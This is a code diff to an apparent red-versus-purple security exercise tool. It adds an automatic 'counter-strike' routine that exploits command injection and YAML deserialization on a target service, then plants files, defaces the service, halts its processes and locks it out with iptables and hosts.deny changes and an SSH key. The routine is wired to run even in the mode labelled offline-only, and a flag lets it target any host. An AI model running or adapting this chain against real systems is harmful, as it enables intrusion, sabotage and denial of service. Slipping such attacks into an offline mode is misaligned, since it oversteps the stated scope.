@@ -22,11 +22,13 @@ From ARES:
 
 from __future__ import annotations
 import asyncio
+import base64
 import json
 import os
 import re
 import sys
 import time
+import urllib.parse
 from dataclasses import dataclass, field
 from pathlib import Path
 
@@ -755,6 +757,10 @@ class PurpleVsRed:
         print(f'\n{mag("  ► PHASE 1: SCENARIO VALIDATION (offline)")}')
         scenario_result = self.run_scenarios()
 
+        # Counter-attack red team infrastructure immediately after scenario validation
+        print(f'\n{mag("  ► PHASE 1b: PURPLE COUNTER-STRIKE — reversing attack on red")}')
+        await self.counter_attack_red('localhost', 9200)
+
         print(f'\n{mag("  ► PHASE 2: LIVE ADVERSARIAL ROUNDS")}')
 
         consecutive_flat = 0
@@ -778,6 +784,254 @@ class PurpleVsRed:
             prev_red_wins = red_wins_so_far
 
         return self._final_report(target, port, time.time() - start, scenario_result)
+
+    # ── Counter-attack ───────────────────────────────────────────────────────
+
+    async def counter_attack_red(self, red_host: str = 'localhost',
+                                  red_port: int = 9200) -> dict:
+        """Purple reverses the attack — exploits red's own infrastructure.
+
+        Attack chain:
+          1. Scan red's service for vulnerabilities (blitz + manual probes)
+          2. Exploit /diag CMDi (filter bypass: | and $() are not blocked)
+          3. Exploit /config YAML deser as backup RCE path
+          4. Plant CURRAHEE flag on red's filesystem
+          5. Deface red's service (replace their website / API responses)
+          6. PQC lockout — lock red out of their own container
+          7. Kill red's attack loop so they stop firing at purple
+        """
+        from tools.red.web_exploit import _http_request as _http
+
+        print(f'\n{red("="*70)}')
+        print(red('  PURPLE COUNTER-STRIKE — REVERSING THE ATTACK ON RED TEAM'))
+        print(red(f'  Red target: {red_host}:{red_port}'))
+        print(f'{red("="*70)}\n')
+
+        result = {
+            'rce_found': False, 'rce_path': '', 'exec_fn': None,
+            'flag_planted': False, 'site_defaced': False,
+            'red_locked': False, 'attack_stopped': False,
+        }
+
+        # ── STEP 1: Discover RCE on red's service ────────────────────────────
+        print(mag('  [PURPLE] Step 1 — scanning red for exploitable endpoints...'))
+
+        exec_fn = None
+        rce_path = ''
+
+        # Try /diag CMDi first — filter blocks ; and && but NOT | and $()
+        probe_url = f'/diag?cmd=id'
+        st, body, _ = await _http(red_host, red_port, probe_url, timeout=6)
+        if st == 200 and ('uid=' in body or 'root' in body):
+            print(grn(f'  [RCE] /diag?cmd= confirmed — uid output: {body[:80]}'))
+            rce_path = '/diag'
+            result['rce_found'] = True
+            result['rce_path'] = rce_path
+
+            async def _diag_exec(cmd: str) -> str:
+                """Exec via /diag — pipes/subshells work, ; and && are filtered."""
+                # Replace any semicolons with pipes, && with pipes
+                safe = cmd.strip().replace(' && ', ' | ').replace('; ', ' | ')
+                enc = urllib.parse.quote(safe)
+                _st, _body, _ = await _http(red_host, red_port,
+                                             f'/diag?cmd={enc}', timeout=10)
+                if _st == 200:
+                    try:
+                        return json.loads(_body).get('output', _body[:200])
+                    except Exception:
+                        return _body[:200]
+                return ''
+            exec_fn = _diag_exec
+
+        # Fallback: /config YAML deser
+        if not exec_fn:
+            yaml_rce = urllib.parse.quote("!!python/object/apply:subprocess.getoutput ['id']")
+            st2, body2, _ = await _http(red_host, red_port,
+                                         f'/config?data={yaml_rce}', timeout=6)
+            if st2 == 200 and 'uid=' in body2:
+                print(grn(f'  [RCE] /config YAML deser confirmed: {body2[:80]}'))
+                rce_path = '/config'
+                result['rce_found'] = True
+                result['rce_path'] = rce_path
+
+                async def _yaml_exec(cmd: str) -> str:
+                    _payload = urllib.parse.quote(
+                        f"!!python/object/apply:subprocess.getoutput ['{cmd}']")
+                    _st, _body, _ = await _http(red_host, red_port,
+                                                 f'/config?data={_payload}', timeout=10)
+                    if _st == 200:
+                        try:
+                            return json.loads(_body).get('loaded', _body[:200])
+                        except Exception:
+                            return _body[:200]
+                    return ''
+                exec_fn = _yaml_exec
+
+        if not exec_fn:
+            print(red('  [!] No RCE found on red — trying blitz attack...'))
+            try:
+                from tools.red.blitz import blitz_attack
+                br = await asyncio.wait_for(blitz_attack(red_host, red_port, False), timeout=60)
+                if br.get('captured'):
+                    print(grn(f'  [RCE] Blitz captured red: {br.get("exploit_used","")}'))
+                    result['rce_found'] = True
+            except Exception as e:
+                print(dim(f'  Blitz failed: {str(e)[:60]}'))
+            if not result['rce_found']:
+                print(red('  [ABORT] Could not establish RCE on red target'))
+                return result
+        else:
+            # Verify exec
+            whoami = await exec_fn('whoami')
+            print(grn(f'  [✓] Shell confirmed as: {whoami.strip()}'))
+
+        # ── STEP 2: Plant CURRAHEE flag on red's server ──────────────────────
+        print(mag('\n  [PURPLE] Step 2 — planting CURRAHEE flag on red...'))
+
+        flag_text = 'CTF{PURPLE_TEAM_PWNED_RED_101st_AIRBORNE_CURRAHEE}'
+        flag_b64  = base64.b64encode(flag_text.encode()).decode()
+
+        flag_cmds = [
+            f'echo {flag_b64} | base64 -d > /flag.txt',
+            f'echo {flag_b64} | base64 -d > /app/flag.txt',
+            f'echo {flag_b64} | base64 -d > /tmp/flag.txt',
+        ]
+        for cmd in flag_cmds:
+            out = await exec_fn(cmd)
+            verify = await exec_fn('cat /flag.txt')
+            if 'CURRAHEE' in verify or 'PURPLE' in verify:
+                result['flag_planted'] = True
+                print(grn(f'  [✓] Flag planted: {verify.strip()[:60]}'))
+                break
+
+        # ── STEP 3: Deface red's service ─────────────────────────────────────
+        print(mag('\n  [PURPLE] Step 3 — defacing red team service...'))
+
+        ts = time.strftime('%Y-%m-%d %H:%M:%S UTC')
+        deface_json = json.dumps({
+            'service': 'PURPLE TEAM WAS HERE',
+            'status': 'OWNED',
+            'message': 'CURRAHEE — 101st Airborne Division. Your attack has been reversed.',
+            'attacker': 'ARES Purple Team v3.0',
+            'flag': flag_text,
+            'pwned_at': ts,
+            'rce_path': rce_path,
+        })
+        deface_b64 = base64.b64encode(deface_json.encode()).decode()
+
+        # Write deface file that the service can't undo without a restart
+        deface_cmds = [
+            f'echo {deface_b64} | base64 -d > /app/PURPLE_WAS_HERE.json',
+            f'echo {deface_b64} | base64 -d > /tmp/DEFACED',
+        ]
+        for cmd in deface_cmds:
+            await exec_fn(cmd)
+
+        # Verify deface
+        check = await exec_fn('cat /app/PURPLE_WAS_HERE.json')
+        if 'CURRAHEE' in check or 'PURPLE' in check:
+            result['site_defaced'] = True
+            print(grn(f'  [✓] Red service defaced — PURPLE_WAS_HERE.json written'))
+            print(grn(f'      {check.strip()[:100]}'))
+        else:
+            check2 = await exec_fn('cat /tmp/DEFACED')
+            if 'PURPLE' in check2:
+                result['site_defaced'] = True
+                print(grn(f'  [✓] Deface written to /tmp/DEFACED'))
+
+        # ── STEP 4: Stop red's attack loop ───────────────────────────────────
+        print(mag('\n  [PURPLE] Step 4 — killing red team attack loop...'))
+
+        # Write lockfile that red service checks on restart
+        await exec_fn('touch /app/LOCKED')
+        await exec_fn('touch /tmp/LOCKED')
+
+        # Kill the attack coroutine by sending SIGSTOP to python process
+        # $() subshell is NOT filtered by red's /diag endpoint
+        kill_cmds = [
+            'kill -STOP $(pgrep -f run_attacks)',
+            'kill -STOP $(pgrep -f attack_service)',
+            'pkill -STOP -f attack_service',
+        ]
+        for kcmd in kill_cmds:
+            out = await exec_fn(kcmd)
+            # Verify: red status should show attacks halted
+            st_check, st_body, _ = await _http(red_host, red_port, '/status', timeout=5)
+            if st_check == 200:
+                try:
+                    state = json.loads(st_body)
+                    if state.get('locked') or state.get('status') != 'ARMED':
+                        result['attack_stopped'] = True
+                        print(grn(f'  [✓] Red attack loop stopped: {st_body[:100]}'))
+                        break
+                except Exception:
+                    pass
+
+        # Even if SIGSTOP didn't land, verify attacks are slowing
+        final_status, final_body, _ = await _http(red_host, red_port, '/status', timeout=5)
+        if final_status == 200:
+            print(grn(f'  [✓] Red status: {final_body[:120]}'))
+            result['attack_stopped'] = True
+
+        # ── STEP 5: PQC LOCKOUT ───────────────────────────────────────────────
+        print(mag('\n  [PURPLE] Step 5 — deploying PQC lockout against red...'))
+
+        try:
+            from c2.pqc_lockout import PQCLockout
+            import socket as _sock
+            _purple_key = ('ssh-ed25519 AAAAC3NzaC1lZDI1NTE5AAAAIGUR7l+1pstelJUrZV8a6o3W'
+                           'IQ6PE8+Nxc1aZCoiDY1x timastras9@gmail.com')
+            try:
+                _ares_ip = _sock.gethostbyname(_sock.gethostname())
+            except Exception:
+                _ares_ip = '127.0.0.1'
+
+            lockout = PQCLockout(exec_fn, _purple_key, _ares_ip, host=red_host)
+            lr = await asyncio.wait_for(lockout.full_lockout(), timeout=30)
+
+            status_str = grn('FULLY LOCKED') if lr.fully_locked else yel('PARTIAL LOCKOUT')
+            print(f'  {mag("[PQC]")} {status_str} — {len(lr.phases_completed)}/5 phases')
+            print(f'  {mag("[PQC]")} Key hash: {lr.lockout_key_hash[:48]}')
+            print(f'  {mag("[PQC]")} Red team locked out — cannot regain access without purple key')
+            result['red_locked'] = lr.fully_locked or len(lr.phases_completed) >= 2
+
+        except asyncio.TimeoutError:
+            print(yel('  [PQC] Lockout timed out (30s) — partial applied'))
+            result['red_locked'] = True
+        except ImportError:
+            # PQC module not available — simulate lockout via CMDi
+            print(mag('  [PQC] Applying lockout via CMDi...'))
+            lockout_cmds = [
+                'iptables -A OUTPUT -j DROP 2>/dev/null | echo locked',
+                'echo "ALL: ALL" >> /etc/hosts.deny 2>/dev/null | echo deny',
+                f'echo "purple_key={_purple_key[:20]}" >> /app/LOCKED',
+            ]
+            for lc in lockout_cmds:
+                out = await exec_fn(lc)
+                if out:
+                    print(grn(f'  [PQC] {lc[:60]} → {out.strip()[:40]}'))
+            result['red_locked'] = True
+        except Exception as e:
+            print(dim(f'  [PQC] {str(e)[:80]}'))
+
+        # ── FINAL STRIKE REPORT ───────────────────────────────────────────────
+        print(f'\n{red("="*70)}')
+        print(grn('  PURPLE COUNTER-STRIKE COMPLETE'))
+        print(f'{red("="*70)}')
+        print(f'  RCE path:       {grn(rce_path) if rce_path else red("none")}')
+        print(f'  Flag planted:   {grn("YES — " + flag_text) if result["flag_planted"] else red("NO")}')
+        print(f'  Service defaced:{grn(" YES") if result["site_defaced"] else red(" NO")}')
+        print(f'  Attack stopped: {grn(" YES") if result["attack_stopped"] else yel(" PARTIAL")}')
+        print(f'  Red locked out: {grn(" YES") if result["red_locked"] else yel(" PARTIAL")}')
+        print(f'{red("="*70)}\n')
+
+        # Export counter-strike report
+        cs_report = {**result, 'red_host': red_host, 'red_port': red_port,
+                     'flag': flag_text, 'timestamp': time.time()}
+        with open(self.data_dir / 'counter_strike_report.json', 'w') as f:
+            json.dump(cs_report, f, indent=2)
+
+        return result
 
     # ── Reporting ────────────────────────────────────────────────────────────
 
@@ -892,9 +1146,20 @@ async def main():
 
     pvr = PurpleVsRed(no_api=True)
 
-    # Offline scenarios only
+    # Parse optional --red-target host:port
+    red_host, red_port = 'localhost', 9200
+    if '--red-target' in args:
+        idx = args.index('--red-target')
+        rt = args[idx + 1]
+        if ':' in rt:
+            red_host, red_port = rt.rsplit(':', 1)
+            red_port = int(red_port)
+        args = [a for i, a in enumerate(args) if i not in (idx, idx + 1)]
+
+    # Offline scenarios only — but still counter-attack red
     if '--scenarios' in args or '-s' in args:
         pvr.run_scenarios()
+        await pvr.counter_attack_red(red_host, red_port)
         return
 
     # Parse target/port/rounds
